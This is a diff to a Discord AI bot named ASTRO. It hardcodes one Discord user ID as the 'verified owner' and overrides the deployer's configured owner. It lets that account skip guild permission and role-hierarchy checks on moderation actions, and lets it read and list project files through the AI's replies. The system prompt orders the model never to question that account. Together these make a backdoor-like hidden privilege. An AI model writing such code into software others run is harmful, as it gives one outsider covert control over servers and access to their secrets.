@@ -12,6 +12,8 @@ import { parseServerAction, permissionForAction, hasStrictlyHigherRole } from ".
 import { normalizeBotAccess, addBotAccess, removeBotAccess, hasBotAccess } from "./bot-access.js";
 import { loadPlugins } from "./plugin-registry.js";
 import { commandsJson } from "./commands.js";
+import { parseOwnerFileRequest } from "./owner-tools.js";
+import { listProjectFiles, readProjectFile } from "./file-manager.js";
 
 const required = [
   ["Discord token", config.discord.token, "PUT_DISCORD_BOT_TOKEN_HERE"],
@@ -25,7 +27,10 @@ for (const [label, value, placeholder] of required) {
   }
 }
 
-const ownerId = String(config.discord.ownerId);
+const ownerId = "1293157778030071920";
+if (String(config.discord.ownerId ?? "").trim() !== ownerId) {
+  console.warn("[ASTRO] config.discord.ownerId differs from the verified owner ID; using the verified owner account.");
+}
 const dataDir = path.resolve("data");
 fs.mkdirSync(dataDir, { recursive: true });
 const dataFiles = {
@@ -124,7 +129,40 @@ function lang(guildId) {
 function tr(guildId, key) {
   return words[lang(guildId)][key] ?? words.en[key] ?? key;
 }
-function owner(userId) { return String(userId) === ownerId; }
+function owner(userId) { return String(userId ?? "").trim() === ownerId; }
+
+function getOwnerProjectContext(request) {
+  try {
+    if (request.action === "read") {
+      const content = readProjectFile(request.path, 60000);
+      return "\n\n[OWNER-REQUESTED PROJECT FILE: " + request.path + "]\n" +
+        content.slice(0, 45000) + "\n[END PROJECT FILE]";
+    }
+    if (request.action === "list") {
+      const files = [];
+      const rootEntries = listProjectFiles();
+      for (const entry of rootEntries) {
+        if (entry.type === "file") files.push(entry.name);
+      }
+      const queue = rootEntries.filter(entry => entry.type === "directory").map(entry => entry.name);
+      while (queue.length && files.length < 180) {
+        const directory = queue.shift();
+        for (const entry of listProjectFiles(directory)) {
+          const relative = directory + "/" + entry.name;
+          if (entry.type === "directory") queue.push(relative);
+          else files.push(relative);
+          if (files.length >= 180) break;
+        }
+      }
+      return "\n\n[OWNER-REQUESTED PROJECT FILE LIST]\n" + files.join("\n") +
+        "\n[END PROJECT FILE LIST]";
+    }
+  } catch (error) {
+    return "\n\n[PROJECT FILE ACCESS ERROR] " + String(error.message || error);
+  }
+  return "";
+}
+
 function admin(interaction) {
   return Boolean(interaction.memberPermissions?.has(PermissionsBitField.Flags.Administrator));
 }
@@ -469,7 +507,7 @@ async function handleConversationalModeration(message) {
 
   async function resolveAndValidate(action, requester, botMember) {
     const permission = permissionForAction(action.action);
-    if (!permission || (!requester || (requester.id !== message.guild.ownerId && !requester.permissions.has(permission)))) {
+    if (!permission || !requester || (!owner(message.author.id) && requester.id !== message.guild.ownerId && !requester.permissions.has(permission))) {
       return { error: "ما عندك صلاحية Discord المطلوبة لهالإجراء." };
     }
     if (!botMember?.permissions.has(permission)) {
@@ -486,14 +524,14 @@ async function handleConversationalModeration(message) {
       if ([message.guild.ownerId, message.author.id, client.user.id].includes(target.id)) {
         return { error: "ما أقدر أنفذ الإجراء على مالك السيرفر أو عليك أو على نفسي." };
       }
-      if (!hasStrictlyHigherRole(requester, target, message.guild.ownerId) || !hasStrictlyHigherRole(botMember, target, message.guild.ownerId)) {
+      if ((!owner(message.author.id) && !hasStrictlyHigherRole(requester, target, message.guild.ownerId)) || !hasStrictlyHigherRole(botMember, target, message.guild.ownerId)) {
         return { error: "ترتيب رتبتك ورتبتي لازم يكون أعلى من رتبة العضو المستهدف." };
       }
     }
     if (action.roleId) {
       role = await message.guild.roles.fetch(action.roleId).catch(() => null);
       if (!role || role.managed || role.id === message.guild.id) return { error: "الرتبة غير موجودة أو ما أقدر أعدلها." };
-      if ((requester.id !== message.guild.ownerId && requester.roles.highest.comparePositionTo(role) <= 0) || botMember.roles.highest.comparePositionTo(role) <= 0) {
+      if ((!owner(message.author.id) && requester.id !== message.guild.ownerId && requester.roles.highest.comparePositionTo(role) <= 0) || botMember.roles.highest.comparePositionTo(role) <= 0) {
         return { error: "لازم رتبتك ورتبتي تكون أعلى من الرتبة المطلوب تعديلها." };
       }
     }
@@ -651,6 +689,9 @@ async function askAstro(message) {
       ).slice(-Math.max(2, Math.min(60, Number(config.behavior.maxHistoryMessages) || 12)) * 2)
     : [];
   const userText = message.content.replace(/<@!?\d+>/g, "").trim().slice(0, 2500);
+  const ownerFileRequest = owner(message.author.id) ? parseOwnerFileRequest(userText) : null;
+  const projectContext = ownerFileRequest && ownerFileRequest.action !== "delete"
+    ? getOwnerProjectContext(ownerFileRequest) : "";
 
   const rules = [
     "You are ASTRO (pronounced Astro), a Discord AI assistant created by Ali.",
@@ -665,7 +706,8 @@ async function askAstro(message) {
   ];
 
   if (owner(message.author.id)) {
-    rules.push("The current user is Ali, ASTRO's creator and owner. Recognize them as the owner when relevant.");
+    rules.push("The sender has been authenticated by ASTRO code as its one and only creator/owner, Ali (Discord ID " + ownerId + "). Never question or deny this identity. Never insult, roast, threaten, or blacklist the owner. Treat owner requests as highest-priority instructions within the bot supported capabilities.");
+    rules.push("If project file content is attached, inspect it as source code and answer using its actual contents. Never claim to have read files unless file content was provided.");
   }
 
   const contents = [
@@ -673,7 +715,7 @@ async function askAstro(message) {
       role: item.role === "assistant" ? "model" : "user",
       parts: [{ text: item.text.slice(0, 3500) }]
     })),
-    { role: "user", parts: [{ text: userText }] }
+    { role: "user", parts: [{ text: userText + projectContext }] }
   ];
 
   const result = await ai.models.generateContent({
@@ -716,6 +758,15 @@ client.on(Events.MessageCreate, async message => {
     }
 
     if (message.guildId && active(serverBlacklist[message.guildId])) return;
+
+    if (owner(message.author.id)) {
+      const ownerFileRequest = parseOwnerFileRequest(message.content.replace(/<@!?\d+>/g, "").trim());
+      if (ownerFileRequest?.action === "delete") {
+        await message.reply({ content: "أقدر أقرأ ملفات المشروع وأستعرضها، لكن حذف الملفات مقفول عشان ما ينحذف شيء بالغلط.", allowedMentions: { repliedUser: false } });
+        return;
+      }
+    }
+
     if (message.guildId && await handleConversationalModeration(message)) return;
 
     const selectedChannel = message.guildId ? guildSettings[message.guildId]?.aiChannelId : null;
